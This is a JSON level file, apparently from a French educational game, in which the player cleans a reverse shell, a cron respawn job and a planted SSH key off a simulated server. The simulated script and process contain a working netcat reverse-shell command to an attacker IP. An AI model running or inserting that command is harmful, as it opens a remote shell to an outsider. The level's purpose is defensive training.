@@ -1,0 +1,356 @@
+{
+  "id": "007",
+  "title": "Porte dérobée chez TransAtlas",
+  "reward": 850,
+  "timeLimitMinutes": 0,
+  "signature": "Hamza",
+  "ticket": {
+    "from": "hamza@transatlas-logistique.ma (responsable IT)",
+    "priority": "HAUTE",
+    "subject": "Notre serveur parle tout seul à un inconnu",
+    "body": [
+      "\"Salut, notre box internet montre une connexion permanente de notre serveur vers une IP étrangère, port 4444.",
+      " On a changé tous les mots de passe la semaine dernière, mais ça continue...",
+      " Tu peux regarder ? Le serveur s'appelle srv-transatlas.\""
+    ]
+  },
+  "role": [
+    "TON RÔLE : tu es connecté (root) au serveur 'srv-transatlas' de la société de transport.",
+    "TON BUT  : couper la connexion du pirate, retirer sa clé d'accès cachée et l'empêcher de revenir."
+  ],
+  "machine": {
+    "hostname": "srv-transatlas",
+    "users": [
+      {
+        "name": "root",
+        "password": "Trans#Root-3312!"
+      },
+      {
+        "name": "hamza",
+        "password": "Atlas-Hamza-2025!"
+      }
+    ],
+    "files": [
+      {
+        "name": "/root/.ssh/authorized_keys",
+        "lines": [
+          "ssh-ed25519 AAAAC3Nza...k9 hamza@laptop-hamza (clé légitime de Hamza)"
+        ]
+      },
+      {
+        "name": "/root/.ssh/authorized_keys2",
+        "lines": [
+          "ssh-rsa AAAAB3NzaC1y...Zq8 root@kali (clé du pirate !)"
+        ]
+      },
+      {
+        "name": "/var/tmp/.update",
+        "lines": [
+          "#!/bin/bash",
+          "nc -e /bin/sh 37.120.198.77 4444  # ouvre un 'shell inversé' vers le pirate"
+        ]
+      },
+      {
+        "name": "auth.log",
+        "lines": [
+          "18/Nov 10:02:11 sshd: Accepted publickey for root from 41.141.7.9 (Hamza, normal)",
+          "19/Nov 02:44:31 sshd: Accepted publickey for root from 37.120.198.77 (clé root@kali)",
+          "21/Nov 03:10:02 sshd: Accepted publickey for root from 37.120.198.77 (clé root@kali)",
+          "25/Nov 09:15:47 sshd: Accepted publickey for root from 41.141.7.9 (Hamza, normal)"
+        ]
+      }
+    ],
+    "processes": [
+      {
+        "pid": 1,
+        "user": "root",
+        "cpu": 0.1,
+        "command": "/sbin/init",
+        "essential": true
+      },
+      {
+        "pid": 318,
+        "user": "root",
+        "cpu": 0.2,
+        "command": "sshd",
+        "essential": true
+      },
+      {
+        "pid": 422,
+        "user": "root",
+        "cpu": 0.0,
+        "command": "cron",
+        "essential": true
+      },
+      {
+        "pid": 805,
+        "user": "postgres",
+        "cpu": 1.8,
+        "command": "postgres (base des livraisons)",
+        "essential": true
+      },
+      {
+        "pid": 4444,
+        "user": "root",
+        "cpu": 0.4,
+        "command": "nc -e /bin/sh 37.120.198.77 4444",
+        "essential": false,
+        "respawnCron": ".update",
+        "respawnFile": "/var/tmp/.update"
+      }
+    ],
+    "cron": [
+      "30 2 * * *  /usr/bin/pg_dump livraisons > /backup/livraisons.sql",
+      "*/10 * * * * /var/tmp/.update"
+    ],
+    "ports": [
+      {
+        "port": 22,
+        "service": "ssh",
+        "address": "0.0.0.0"
+      },
+      {
+        "port": 5432,
+        "service": "postgres (base)",
+        "address": "127.0.0.1"
+      }
+    ],
+    "logins": [
+      "root   41.141.7.9        25/Nov 09:15   (Hamza)",
+      "root   37.120.198.77     21/Nov 03:10   (inconnu, la nuit)",
+      "root   37.120.198.77     19/Nov 02:44   (inconnu, la nuit)"
+    ]
+  },
+  "objectives": [
+    {
+      "id": "shell",
+      "label": "shell inversé coupé",
+      "type": "processKilled",
+      "process": "nc -e"
+    },
+    {
+      "id": "cron",
+      "label": "relance supprimée",
+      "type": "cronRemoved",
+      "contains": ".update"
+    },
+    {
+      "id": "script",
+      "label": "script pirate supprimé",
+      "type": "fileDeleted",
+      "file": "/var/tmp/.update"
+    },
+    {
+      "id": "key",
+      "label": "clé SSH du pirate retirée",
+      "type": "fileDeleted",
+      "file": "/root/.ssh/authorized_keys2"
+    },
+    {
+      "id": "ip",
+      "label": "IP du pirate bloquée",
+      "type": "ipBlocked",
+      "ip": "37.120.198.77"
+    }
+  ],
+  "warnings": [
+    {
+      "when": "fileDeleted",
+      "value": "/root/.ssh/authorized_keys",
+      "message": [
+        "Attention : c'était la clé LÉGITIME de Hamza. Il ne pourra plus se connecter ! La clé du pirate est dans authorized_keys2."
+      ]
+    },
+    {
+      "when": "processKilled",
+      "value": "postgres",
+      "message": [
+        "ATTENTION : postgres, c'est la base des livraisons ! Les camions ne savent plus où aller..."
+      ]
+    },
+    {
+      "when": "ipBlocked",
+      "value": "41.141.7.9",
+      "message": [
+        "Attention : 41.141.7.9 est Hamza (connexion normale). Débloque-le :  ufw allow 41.141.7.9"
+      ]
+    }
+  ],
+  "steps": [
+    {
+      "title": "Voir les connexions",
+      "instruction": "Regarde les connexions et les ports :  netstat",
+      "doneWhen": {
+        "type": "commandRun",
+        "command": "netstat"
+      },
+      "explanation": [
+        "[OK] Rien d'anormal dans les ports qui ÉCOUTENT : la connexion vers le pirate part DE l'intérieur.",
+        "     C'est un 'shell inversé' : le serveur appelle le pirate, ce qui traverse la plupart des pare-feux."
+      ],
+      "hints": [
+        "Les connexions réseau se voient avec une commande de 7 lettres.",
+        "Elle commence par net.",
+        "Tape exactement :  netstat"
+      ],
+      "impliedByLater": true
+    },
+    {
+      "title": "Trouver le programme",
+      "instruction": "Liste les programmes :  ps",
+      "doneWhen": {
+        "type": "commandRun",
+        "command": "ps"
+      },
+      "explanation": [
+        "[OK] 'nc -e /bin/sh 37.120.198.77 4444' : netcat donne un terminal (/bin/sh) au pirate, à distance."
+      ],
+      "hints": [
+        "Regarde la liste des programmes en cours.",
+        "La commande a 2 lettres.",
+        "Tape exactement :  ps"
+      ],
+      "impliedByLater": true
+    },
+    {
+      "title": "Couper la connexion",
+      "instruction": "Arrête le shell inversé :  kill 4444",
+      "doneWhen": {
+        "type": "objective",
+        "objective": "shell"
+      },
+      "explanation": [
+        "[OK] Connexion coupée. Mais une tâche risque de la relancer..."
+      ],
+      "hints": [
+        "Le PID de nc est dans ps.",
+        "C'est 4444 (comme le port, le pirate aime les nombres faciles).",
+        "Tape exactement :  kill 4444"
+      ],
+      "impliedByLater": true
+    },
+    {
+      "title": "Supprimer la relance",
+      "instruction": "Regarde puis supprime la tâche pirate :  crontab -l  puis  crontab -d 2",
+      "doneWhen": {
+        "type": "objective",
+        "objective": "cron"
+      },
+      "explanation": [
+        "[OK] La tâche qui relançait /var/tmp/.update toutes les 10 minutes est supprimée."
+      ],
+      "hints": [
+        "Une tâche cron relance le script toutes les 10 minutes.",
+        "C'est la ligne n°2 (la n°1 est la sauvegarde de la base).",
+        "Tape :  crontab -d 2"
+      ]
+    },
+    {
+      "title": "Supprimer le script",
+      "instruction": "Supprime le script caché :  rm /var/tmp/.update",
+      "doneWhen": {
+        "type": "objective",
+        "objective": "script"
+      },
+      "explanation": [
+        "[OK] Le script du pirate est supprimé."
+      ],
+      "hints": [
+        "Le script est un fichier caché dans /var/tmp.",
+        "Son nom commence par un point.",
+        "Tape exactement :  rm /var/tmp/.update"
+      ]
+    },
+    {
+      "title": "Trouver la clé cachée",
+      "instruction": "Cherche comment il entre sans mot de passe :  find authorized",
+      "doneWhen": {
+        "type": "commandRun",
+        "command": "find"
+      },
+      "explanation": [
+        "[OK] Deux fichiers ! authorized_keys (la clé de Hamza) et authorized_keys2 (root@kali, le pirate).",
+        "     Avec une CLÉ SSH, changer les mots de passe ne sert à rien : c'est pour ça qu'il revenait."
+      ],
+      "hints": [
+        "Les clés SSH autorisées sont dans un fichier 'authorized_keys'.",
+        "Cherche ce mot avec find.",
+        "Tape exactement :  find authorized"
+      ],
+      "impliedByLater": true
+    },
+    {
+      "title": "Retirer la clé du pirate",
+      "instruction": "Supprime la clé du pirate :  rm /root/.ssh/authorized_keys2",
+      "doneWhen": {
+        "type": "objective",
+        "objective": "key"
+      },
+      "explanation": [
+        "[OK] La porte dérobée est fermée. La clé de Hamza, elle, est toujours là."
+      ],
+      "hints": [
+        "La clé du pirate est marquée root@kali.",
+        "Elle est dans authorized_keys2 (pas dans authorized_keys !).",
+        "Tape :  rm /root/.ssh/authorized_keys2"
+      ]
+    },
+    {
+      "title": "Bloquer le pirate",
+      "instruction": "Bloque son adresse :  ufw deny 37.120.198.77",
+      "doneWhen": {
+        "type": "objective",
+        "objective": "ip"
+      },
+      "explanation": [
+        "[OK] Le pirate est bloqué. Conseil : interdire la connexion directe de root en SSH."
+      ],
+      "hints": [
+        "L'IP du pirate apparaît dans ps et dans auth.log.",
+        "C'est 37.120.198.77.",
+        "Tape exactement :  ufw deny 37.120.198.77"
+      ]
+    }
+  ],
+  "lesson": [
+    "FICHE DE COURS : CLÉ SSH ET SHELL INVERSÉ",
+    "",
+    "1. Une CLÉ SSH permet d'entrer sans mot de passe : changer les mots de passe ne suffit pas !",
+    "2. Les pirates cachent leur clé dans des fichiers peu surveillés (authorized_keys2).",
+    "3. Un SHELL INVERSÉ (nc -e /bin/sh IP port) : le serveur appelle le pirate, de l'intérieur vers l'extérieur.",
+    "4. Nettoyer : couper la connexion, supprimer la relance (cron) et le script, retirer la clé.",
+    "5. Prévenir : vérifier régulièrement les clés autorisées et interdire 'root' en SSH (PermitRootLogin no)."
+  ],
+  "quiz": [
+    {
+      "question": "Pourquoi le pirate revenait-il malgré les nouveaux mots de passe ?",
+      "choices": [
+        "il avait ajouté sa propre clé SSH",
+        "il devinait les mots de passe",
+        "le serveur était trop vieux"
+      ],
+      "answer": 0,
+      "explanation": "Une clé SSH autorisée suffit pour entrer, sans aucun mot de passe."
+    },
+    {
+      "question": "Un 'shell inversé', c'est :",
+      "choices": [
+        "le serveur qui ouvre une connexion vers le pirate",
+        "un terminal à l'envers",
+        "un antivirus"
+      ],
+      "answer": 0,
+      "explanation": "La connexion part de l'intérieur, donc les pare-feux la laissent souvent passer."
+    },
+    {
+      "question": "Quelle clé fallait-il garder ?",
+      "choices": [
+        "celle de hamza@laptop-hamza",
+        "celle de root@kali",
+        "aucune"
+      ],
+      "answer": 0,
+      "explanation": "Supprimer la clé légitime aurait bloqué Hamza, le vrai administrateur."
+    }
+  ]
+}
